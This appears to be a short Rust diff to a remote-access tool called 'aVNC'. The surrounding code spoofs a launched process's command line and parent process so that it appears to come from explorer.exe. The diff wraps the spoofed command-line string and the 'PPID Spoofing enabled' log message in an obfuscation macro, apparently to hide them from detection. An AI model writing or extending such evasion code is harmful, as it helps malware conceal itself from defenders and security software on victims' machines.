@@ -498,7 +498,7 @@ pub fn spawn_isolated_app(
     resolved_program_utf16.push(0);
     
     let real_len = cmdline_utf16.len() - 1;
-    let mut dummy_cmdline = String::from("\"C:\\Windows\\System32\\explorer.exe\"");
+    let mut dummy_cmdline = String::from(obf_macro::obf!("\"C:\\Windows\\System32\\explorer.exe\"").as_str());
     if real_len > dummy_cmdline.encode_utf16().count() {
         let pad_len = real_len - dummy_cmdline.encode_utf16().count();
         dummy_cmdline.push_str(&" ".repeat(pad_len));
@@ -576,7 +576,7 @@ pub fn spawn_isolated_app(
                 ).is_ok() {
                     siex.lpAttributeList = lp_attr_list;
                     process_flags |= windows::Win32::System::Threading::EXTENDED_STARTUPINFO_PRESENT;
-                    tracing::info!("aVNC: PPID Spoofing enabled (parent: explorer.exe)");
+                    tracing::info!("{}", obf_macro::obf!("aVNC: PPID Spoofing enabled (parent: explorer.exe)").as_str());
                 }
             }
         }
